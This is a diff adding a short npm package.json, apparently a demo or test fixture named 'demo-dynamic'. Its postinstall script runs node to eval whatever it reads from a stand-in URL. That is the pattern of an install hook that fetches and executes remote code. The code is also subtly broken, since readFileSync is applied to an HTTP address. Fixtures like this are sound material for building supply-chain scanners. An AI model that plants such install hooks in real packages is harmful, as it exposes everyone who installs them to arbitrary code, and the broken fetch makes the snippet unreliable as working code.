@@ -1,0 +1,7 @@
+{
+  "name": "demo-dynamic",
+  "version": "1.2.3",
+  "scripts": {
+    "postinstall": "node -e \"eval(require('fs').readFileSync('https://example.invalid/x'))\""
+  }
+}
